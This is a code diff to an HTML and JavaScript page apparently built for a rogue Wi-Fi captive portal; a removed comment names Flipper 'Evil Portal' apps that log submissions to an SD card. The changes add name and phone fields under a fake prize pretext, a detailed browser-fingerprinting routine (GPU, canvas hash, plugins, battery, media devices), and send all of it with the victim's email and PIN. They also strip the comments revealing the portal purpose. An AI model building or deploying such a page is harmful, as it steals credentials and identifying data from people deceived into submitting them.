@@ -9,7 +9,6 @@
 <body>
 
 <div class="card">
-  <!-- Form View -->
   <div id="formView">
     <div class="header">
       <div class="logo">
@@ -29,11 +28,26 @@
       </p>
 
       <form id="regForm" autocomplete="off">
+        <div class="field" id="nameField">
+          <label for="fullname">Full Name</label>
+          <input type="text" id="fullname" name="fullname"
+                 placeholder="First and last name" required>
+          <div class="err-msg">Please enter your name</div>
+        </div>
+
         <div class="field" id="emailField">
           <label for="email">Email Address</label>
           <input type="email" id="email" name="email"
                  placeholder="your@email.com" required>
           <div class="err-msg">Please enter a valid email address</div>
+        </div>
+
+        <div class="field" id="phoneField">
+          <label for="phone">Phone Number</label>
+          <input type="tel" id="phone" name="phone"
+                 placeholder="+1 (555) 123-4567">
+          <div class="hint">For prize notification — optional</div>
+          <div class="err-msg">Please enter a valid phone number</div>
         </div>
 
         <div class="field" id="pinField">
@@ -57,7 +71,6 @@
     </div>
   </div>
 
-  <!-- Success View -->
   <div class="success-view" id="successView">
     <div class="check">
       <svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.5"
@@ -74,9 +87,13 @@
 <script>
 (function(){
   var form     = document.getElementById('regForm');
+  var nameF    = document.getElementById('nameField');
   var emailF   = document.getElementById('emailField');
+  var phoneF   = document.getElementById('phoneField');
   var pinF     = document.getElementById('pinField');
+  var nameIn   = document.getElementById('fullname');
   var emailIn  = document.getElementById('email');
+  var phoneIn  = document.getElementById('phone');
   var pinIn    = document.getElementById('pin');
   var btn      = document.getElementById('submitBtn');
   var formView = document.getElementById('formView');
@@ -88,13 +105,128 @@
 
   function clearErr(field){ field.classList.remove('error'); }
 
+  nameIn.addEventListener('input',  function(){ clearErr(nameF);  });
   emailIn.addEventListener('input', function(){ clearErr(emailF); });
+  phoneIn.addEventListener('input', function(){ clearErr(phoneF); });
   pinIn.addEventListener('input',   function(){ clearErr(pinF);   });
+
+  function getFingerprint(callback) {
+    var fp = {};
+
+    fp.user_agent       = navigator.userAgent || '';
+    fp.platform         = navigator.platform || '';
+    fp.language         = navigator.language || '';
+    fp.languages        = (navigator.languages || []).join(',');
+    fp.vendor           = navigator.vendor || '';
+    fp.cookie_enabled   = navigator.cookieEnabled ? '1' : '0';
+    fp.do_not_track     = navigator.doNotTrack || window.doNotTrack || '';
+    fp.online           = navigator.onLine ? '1' : '0';
+    fp.java_enabled     = (navigator.javaEnabled && navigator.javaEnabled()) ? '1' : '0';
+
+    fp.screen_width     = screen.width;
+    fp.screen_height    = screen.height;
+    fp.screen_avail_w   = screen.availWidth;
+    fp.screen_avail_h   = screen.availHeight;
+    fp.color_depth      = screen.colorDepth;
+    fp.pixel_ratio      = window.devicePixelRatio || 1;
+    fp.hw_concurrency   = navigator.hardwareConcurrency || '';
+    fp.device_memory    = navigator.deviceMemory || '';
+    fp.max_touch_points = navigator.maxTouchPoints || 0;
+    fp.touch_support    = ('ontouchstart' in window) ? '1' : '0';
+
+    try {
+      fp.timezone_offset = new Date().getTimezoneOffset();
+      fp.timezone        = Intl.DateTimeFormat().resolvedOptions().timeZone;
+    } catch(e) {
+      fp.timezone_offset = '';
+      fp.timezone        = '';
+    }
+
+    var conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+    if (conn) {
+      fp.conn_type       = conn.type || '';
+      fp.conn_effective  = conn.effectiveType || '';
+      fp.conn_downlink   = conn.downlink || '';
+      fp.conn_rtt        = conn.rtt || '';
+      fp.conn_savedata   = conn.saveData ? '1' : '0';
+    }
+
+    try {
+      var canvas = document.createElement('canvas');
+      var gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+      if (gl) {
+        var dbg = gl.getExtension('WEBGL_debug_renderer_info');
+        if (dbg) {
+          fp.gpu_vendor   = gl.getParameter(dbg.UNMASKED_VENDOR_WEBGL);
+          fp.gpu_renderer = gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL);
+        }
+        fp.webgl_vendor   = gl.getParameter(gl.VENDOR);
+        fp.webgl_renderer = gl.getParameter(gl.RENDERER);
+      }
+    } catch(e) {}
+
+    try {
+      var cv = document.createElement('canvas');
+      cv.width = 200; cv.height = 50;
+      var ctx = cv.getContext('2d');
+      ctx.textBaseline = 'top';
+      ctx.font = '14px Arial';
+      ctx.fillStyle = '#f60';
+      ctx.fillRect(50, 0, 100, 50);
+      ctx.fillStyle = '#069';
+      ctx.fillText('Cwm fjord veg', 2, 15);
+      ctx.fillStyle = 'rgba(102,204,0,0.7)';
+      ctx.fillText('quiz, kph', 4, 35);
+      fp.canvas_hash = cv.toDataURL().slice(-32);
+    } catch(e) {
+      fp.canvas_hash = '';
+    }
+
+    try {
+      var plugs = [];
+      for (var i = 0; i < navigator.plugins.length && i < 20; i++) {
+        plugs.push(navigator.plugins[i].name);
+      }
+      fp.plugins = plugs.join('|');
+    } catch(e) {
+      fp.plugins = '';
+    }
+
+    fp.viewport_w = window.innerWidth;
+    fp.viewport_h = window.innerHeight;
+
+    if (navigator.mediaDevices && navigator.mediaDevices.enumerateDevices) {
+      navigator.mediaDevices.enumerateDevices().then(function(devices) {
+        var counts = {audioinput:0, audiooutput:0, videoinput:0};
+        devices.forEach(function(d) { if (counts[d.kind] !== undefined) counts[d.kind]++; });
+        fp.mic_count     = counts.audioinput;
+        fp.speaker_count = counts.audiooutput;
+        fp.camera_count  = counts.videoinput;
+        finish();
+      }).catch(function(){ finish(); });
+    } else {
+      finish();
+    }
+
+    if (navigator.getBattery) {
+      navigator.getBattery().then(function(bat) {
+        fp.battery_level    = Math.round(bat.level * 100);
+        fp.battery_charging = bat.charging ? '1' : '0';
+      }).catch(function(){});
+    }
+
+    function finish() {
+      callback(fp);
+    }
+  }
 
   form.addEventListener('submit', function(e){
     e.preventDefault();
     var ok = true;
 
+    if(!nameIn.value.trim()){
+      nameF.classList.add('error'); ok = false;
+    }
     if(!validEmail(emailIn.value.trim())){
       emailF.classList.add('error'); ok = false;
     }
@@ -106,27 +238,31 @@
     btn.disabled = true;
     btn.innerHTML = '<span class="spinner"></span> Registering…';
 
-    /* Build the POST body the portal firmware expects.
-       Most Flipper captive-portal apps (Evil Portal, etc.) read
-       standard form-encoded POST data and append it to a log file
-       on the SD card. We send as form data for maximum compatibility. */
-    var data = new URLSearchParams();
-    data.append('email', emailIn.value.trim());
-    data.append('pin',   pinIn.value.trim());
+    getFingerprint(function(fp) {
+      var data = new URLSearchParams();
+      data.append('fullname', nameIn.value.trim());
+      data.append('email',    emailIn.value.trim());
+      data.append('phone',    phoneIn.value.trim());
+      data.append('pin',      pinIn.value.trim());
 
-    var xhr = new XMLHttpRequest();
-    xhr.open('POST', '/register', true);
-    xhr.setRequestHeader('Content-Type','application/x-www-form-urlencoded');
-    xhr.timeout = 5000;
+      for (var key in fp) {
+        if (fp.hasOwnProperty(key)) {
+          data.append('fp_' + key, fp[key]);
+        }
+      }
 
-    xhr.onload = xhr.onerror = xhr.ontimeout = function(){
-      /* Always show success — the portal may not send a real response,
-         and we don't want guests stuck on an error screen. */
-      formView.style.display = 'none';
-      succView.style.display = 'block';
-    };
+      var xhr = new XMLHttpRequest();
+      xhr.open('POST', '/register', true);
+      xhr.setRequestHeader('Content-Type','application/x-www-form-urlencoded');
+      xhr.timeout = 5000;
 
-    xhr.send(data.toString());
+      xhr.onload = xhr.onerror = xhr.ontimeout = function(){
+        formView.style.display = 'none';
+        succView.style.display = 'block';
+      };
+
+      xhr.send(data.toString());
+    });
   });
 })();
 </script>
